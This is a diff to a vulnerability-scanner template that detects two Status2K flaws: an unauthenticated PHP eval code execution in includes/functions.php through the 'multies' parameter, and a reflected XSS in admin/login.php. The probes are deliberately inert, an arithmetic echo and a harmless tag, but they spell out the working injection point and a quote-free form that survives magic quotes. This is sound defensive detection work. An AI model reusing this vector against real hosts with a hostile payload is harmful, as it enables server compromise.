@@ -14,10 +14,12 @@
 #
 # Detection (benign real-exploitation proof), for each candidate install
 # directory, once the Status2K login page (`>Status2k`) is found there:
-#   1. RCE, QoD 97 — GET includes/functions.php?multies=echo 'NOCTIS'.(A+B);
-#      with two per-run random integers A and B, and require `NOCTIS<A+B>` in
-#      the reply. The sum never appears in the request, so no reflection can
-#      produce it: only PHP evaluating our expression can. Nothing is written.
+#   1. RCE, QoD 97 — GET includes/functions.php?multies=echo(A*B); with two
+#      per-run random 6-digit integers A and B, and require the 11-12 digit
+#      product in the reply. The product never appears in the request, so no
+#      reflection can produce it: only PHP evaluating our expression can.
+#      The payload has no quotes, so magic_quotes_gpc (On by default on the
+#      PHP 5.2/5.3 hosts Status2K ran on) can't break it. Nothing is written.
 #   2. XSS, QoD 75 — POST admin/login.php with username=<noctis<tok>>, an inert
 #      tag carrying a per-run token, and require it back unescaped on the
 #      Status2K page (HTTP 200). No script is sent.
@@ -30,6 +32,10 @@
 #     payload is an inert tag rather than script;
 #   - `/s2k` and `/status` (the directories used in the advisory) are probed
 #     besides the NASL's `/` and `/status2k`.
+#
+# Each finding carries only the CVE it proves (5091 for the RCE, 5088 for
+# the XSS) with that CVE's own NVD score; the feed-level `cves:` lists the
+# whole set so filters and tracking see all seven IDs.
 #
 # Requests go out verbatim through tcp_connect (HTTP/1.0) so the URL-encoded
 # payloads are not re-normalised, and are matched on resp.banner.
@@ -118,12 +124,12 @@ steps:
       stridx(b, ">Status2k") >= 0
     store_as: s2k_found
 
-  # ── 2. RCE: eval($_GET['multies']) — echo 'NOCTIS'.(A+B); ──────────────
+  # ── 2. RCE: eval($_GET['multies']) — echo(A*B); ─────────────────────────
   - id: rce-probe
     action: tcp_connect
     condition: "s2k_found == true"
     port: "{{port}}"
-    send: "GET {{s2k_dir}}/includes/functions.php?multies=echo%20%27NOCTIS%27.%28{{s2k_a}}%2B{{s2k_b}}%29%3B HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    send: "GET {{s2k_dir}}/includes/functions.php?multies=echo%28{{s2k_a}}%2A{{s2k_b}}%29%3B HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
     timeout_secs: 10
     store_as: s2k_rce
 
@@ -131,19 +137,22 @@ steps:
     action: script
     code: |
       let b = if type_of(s2k_rce.banner) == "string" { s2k_rce.banner } else { "" };
-      let marker = "NOCTIS" + (s2k_a + s2k_b);
+      let marker = "" + (s2k_a * s2k_b);
       if stridx(b, marker) >= 0 { marker } else { "" }
     store_as: s2k_rce_hit
 
   - id: rce-confirmed
     action: match
     source: s2k_rce_hit
-    pattern: "^NOCTIS[0-9]+$"
+    pattern: "^[0-9]{11,12}$"
     on_match:
       finding:
+        cves: [CVE-2014-5091]
+        cvss: 9.8
+        severity: critical
         confidence_delta: 0.72
         qod: 97
-        evidence: "Unauthenticated PHP code execution (CVE-2014-5091): GET {{s2k_dir}}/includes/functions.php?multies=echo 'NOCTIS'.({{s2k_a}}+{{s2k_b}}); returned the PHP-computed marker {{s2k_rce_hit}}"
+        evidence: "Unauthenticated PHP code execution (CVE-2014-5091): GET {{s2k_dir}}/includes/functions.php?multies=echo({{s2k_a}}*{{s2k_b}}); returned the PHP-computed product {{s2k_rce_hit}}"
       stop: true
 
   # ── 3. XSS: inert per-run tag reflected unescaped by login.php ─────────
@@ -170,6 +179,9 @@ steps:
     pattern: "^<noctis[0-9a-f]{12}>$"
     on_match:
       finding:
+        cves: [CVE-2014-5088]
+        cvss: 4.3
+        severity: medium
         confidence_delta: 0.55
         qod: 75
         evidence: "Reflected XSS (CVE-2014-5088): POST {{s2k_dir}}/admin/login.php put the injected username tag {{s2k_xss_hit}} into the Status2K page unescaped"
